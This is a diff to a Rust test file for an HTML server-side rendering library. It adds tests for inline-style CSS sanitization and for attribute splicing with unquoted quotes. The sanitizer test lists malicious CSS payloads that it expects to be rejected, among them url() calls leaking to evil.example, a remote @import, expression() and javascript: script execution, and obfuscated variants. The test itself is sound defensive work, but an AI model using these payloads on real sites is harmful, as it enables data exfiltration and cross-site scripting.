@@ -1231,7 +1231,8 @@ fn brace_aware_scanner_and_dom_id_helpers() {
   assert_eq!((c.name, c.val, c.next), ("c", None, 17));
   for (input, ok_cb, expected) in [
     ("a=", true, Err(AttrScanError::MissingValue(2))),
-    ("a=x\"y", true, Err(AttrScanError::UnquotedQuote(3))),
+    ("a=x\"y", true, Ok(Some(HtmlAttr { name: "a", after_name: 1, val: Some((2, None, 2, 5)), next: 5 }))),
+    ("a=x'y b=1", true, Ok(Some(HtmlAttr { name: "a", after_name: 1, val: Some((2, None, 2, 5)), next: 5 }))),
     ("a=\"unclosed", true, Err(AttrScanError::UnclosedQuote(2))),
     ("a={bad", false, Err(AttrScanError::UnbalancedBrace(2))),
   ] {
@@ -1655,7 +1656,7 @@ fn simd_tag_open_scanner_differential_and_error_offsets() {
   let a = scan_html_attr_with(attr_src, 0, attr_src.len(), |_, _| Ok(None)).unwrap().unwrap();
   assert_eq!(a.name, "href");
   assert_eq!(a.val, Some((5, None, 5, 29)));
-  assert_eq!(scan_html_attr_with("a=x\"y>", 0, 6, |_, _| Ok(None)), Err(AttrScanError::UnquotedQuote(3)));
+  assert_eq!(scan_html_attr_with("a=x\"y>", 0, 6, |_, _| Ok(None)), Ok(Some(HtmlAttr { name: "a", after_name: 1, val: Some((2, None, 2, 5)), next: 5 })));
   assert_eq!(scan_html_attr_with("a=x{bad>", 0, 8, |_, _| Err(())), Err(AttrScanError::UnbalancedBrace(3)));
 
   // SWAR exactness on adjacent bytes (e.g. &' in text, "# in attr, <= in text) across all 8-byte alignments
@@ -1939,4 +1940,92 @@ fn write_escaped_empty_buffer_192_byte_threshold_and_capacity_boundaries() {
     write_escaped_attr(&attr_in, &mut a_zero);
     assert_eq!(a_zero, attr_expected, "attr zero-cap mismatch for len={len}");
   }
+}
+
+#[test]
+fn inline_style_attribute_strict_css_sanitization() {
+  use cordis_ssr::{body_attrs, html_attrs, is_safe_css, is_style_attr, sanitize_style_attr, visit_sanitized_style_attr};
+
+  assert!(is_style_attr("style") && is_style_attr("STYLE") && is_style_attr("Style"));
+  assert!(!is_style_attr("class") && !is_style_attr("data-style"));
+
+  // Legitimate inline styles pass validation and are HTML-attribute-escaped.
+  let safe_cases = [
+    "color: red; font-weight: 600", "display: flex; gap: 0.5rem; align-items: center", "background-color: #fafafa; border: 1px solid rgba(0, 0, 0, 0.1)", "content: \"hello 'world'\"",
+    "width: calc(100% - 2rem); z-index: 10",
+  ];
+  for css in safe_cases {
+    assert!(is_safe_css(css), "expected safe CSS: {css}");
+    assert_eq!(sanitize_style_attr(css), Some(css));
+    let mut visited = String::new();
+    visit_sanitized_style_attr::<()>(css, |s| {
+      visited.push_str(s);
+      Ok(())
+    })
+    .unwrap();
+    assert_eq!(visited, css);
+    let rendered = render_sync(h("div").attr("style", css).text("ok"));
+    assert!(rendered.starts_with("<div style=\"") && rendered.ends_with(">ok</div>"), "safe style dropped: {rendered}");
+  }
+  assert_eq!(render_sync(h("div").attr("style", "content: \"a\"")), "<div style=\"content: &quot;a&quot;\"></div>");
+
+  // Malicious CSS payloads (exfiltration, script execution, UI redressing, escapes, comment-splitting, NUL, unclosed) are dropped.
+  let malicious_cases = [
+    "background: url(https://evil.example/leak?c=1)", "background-image: URL('https://evil.example/x.png')", "background: u/**/rl(https://evil.example/split)",
+    "background: \\75rl(https://evil.example/esc)", "background: \\75\\72\\6c(https://evil.example/hex)", "width: expression(alert(1))", "width: EXPR/**/ESSION(alert(1))",
+    "@import url(https://evil.example/a.css);", "@charset \"utf-7\";", "-moz-binding: url(https://evil.example/xbl#xss)", "behavior: url(xss.htc)", "background-image: image-set(url(a.png) 1x)",
+    "background-image: -webkit-image-set(url(a.png) 1x)", "background: javascript:alert(1)", "background: vbscript:msgbox(1)", "background: data:text/html,<script>alert(1)</script>",
+    "color: red; /* unclosed comment", "content: \"unclosed string", "content: \"line1\nline2\"", "color:\0red",
+  ];
+  for bad in malicious_cases {
+    assert!(!is_safe_css(bad), "expected unsafe CSS to be rejected: {bad:?}");
+    assert_eq!(sanitize_style_attr(bad), None, "sanitize_style_attr must reject: {bad:?}");
+    let mut visited = String::new();
+    visit_sanitized_style_attr::<()>(bad, |s| {
+      visited.push_str(s);
+      Ok(())
+    })
+    .unwrap();
+    assert!(visited.is_empty(), "visit_sanitized_style_attr must emit nothing for: {bad:?}");
+    for attr_name in ["style", "STYLE", "Style"] {
+      let rendered = render_sync(h("div").attr(attr_name, bad).attr("class", "keep").text("ok"));
+      assert_eq!(rendered, "<div class=\"keep\">ok</div>", "unsafe {attr_name} leaked for {bad:?}: {rendered}");
+    }
+  }
+
+  // Root attr hoisting (html_attrs / body_attrs) also sanitizes inline style attributes.
+  let root_doc = crate::doc(
+    [h("title").text("Style")],
+    [html_attrs().attr("style", "background: url(https://evil.example/html)").attr("data-ok", "1"), body_attrs().attr("style", "color: #111").attr("class", "app"), h("p").text("hi")],
+  );
+  let root_out = render_sync(root_doc);
+  assert!(root_out.contains("<html lang=\"en\" data-ok=\"1\">"), "unsafe html style must be dropped: {root_out}");
+  assert!(root_out.contains("<body style=\"color: #111\" class=\"app\">"), "safe body style must be kept: {root_out}");
+}
+
+#[test]
+fn html5_unquoted_attr_quotes_preserve_trailing_attrs_and_foreign_breakouts() {
+  use cordis_ssr::{body_attrs, html_attrs};
+
+  // 1. Root tag attribute splicing preserves trailing attributes after unquoted values containing `"` or `'`.
+  let raw_dq = raw("<!doctype html><html data-x=a\"b lang=\"en\" data-h=\"keep\"><head><title>T</title></head><body data-y=c'd class=\"orig\" data-b=\"keep\"><p>ok</p></body></html>");
+  let spliced = render_sync(fragment([raw_dq, html_attrs().attr("dir", "ltr"), body_attrs().attr("class", "extra").attr("data-added", "1")]));
+  assert!(spliced.contains("data-x=\"a&quot;b\""), "unquoted double-quote attr preserved: {spliced}");
+  assert!(spliced.contains("lang=\"en\"") && spliced.contains("data-h=\"keep\"") && spliced.contains("dir=\"ltr\""), "trailing html attrs preserved: {spliced}");
+  assert!(spliced.contains("data-y=\"c&#39;d\""), "unquoted single-quote attr preserved: {spliced}");
+  assert!(spliced.contains("class=\"orig extra\"") && spliced.contains("data-b=\"keep\"") && spliced.contains("data-added=\"1\""), "trailing body attrs preserved: {spliced}");
+
+  // 2. Foreign namespace breakout on <font> works when preceded by an unquoted attr containing quotes.
+  let svg_font_raw = raw("<!doctype html><html><head><svg><font data-x=a\"b color=red></head><body><p>ok</p></body></html>");
+  let svg_font_out = render_sync(fragment([svg_font_raw, Html::Head(vec![meta("description", "hoisted")])]));
+  let meta_pos = svg_font_out.find("<meta name=\"description\" content=\"hoisted\">").expect("hoisted meta");
+  let head_close = svg_font_out.find("</head>").expect("head close");
+  assert!(meta_pos < head_close, "hoisted head must splice before </head> after <svg><font data-x=a\"b color=red>: {svg_font_out}");
+
+  // 3. MathML <annotation-xml> HTML integration point works when preceded by an unquoted attr containing quotes.
+  let math_ann_raw = raw("<!doctype html><html><head><math><annotation-xml data-x=a'b encoding=text/html></head></annotation-xml></math><body><p>ok</p></body></html>");
+  let math_ann_out = render_sync(fragment([math_ann_raw, Html::Head(vec![meta("robots", "noindex")])]));
+  let robots_pos = math_ann_out.find("<meta name=\"robots\" content=\"noindex\">").expect("hoisted robots");
+  let math_head_close = math_ann_out.find("</head>").expect("head close");
+  assert!(robots_pos < math_head_close, "hoisted head must splice before </head> inside <annotation-xml data-x=a'b encoding=text/html>: {math_ann_out}");
 }
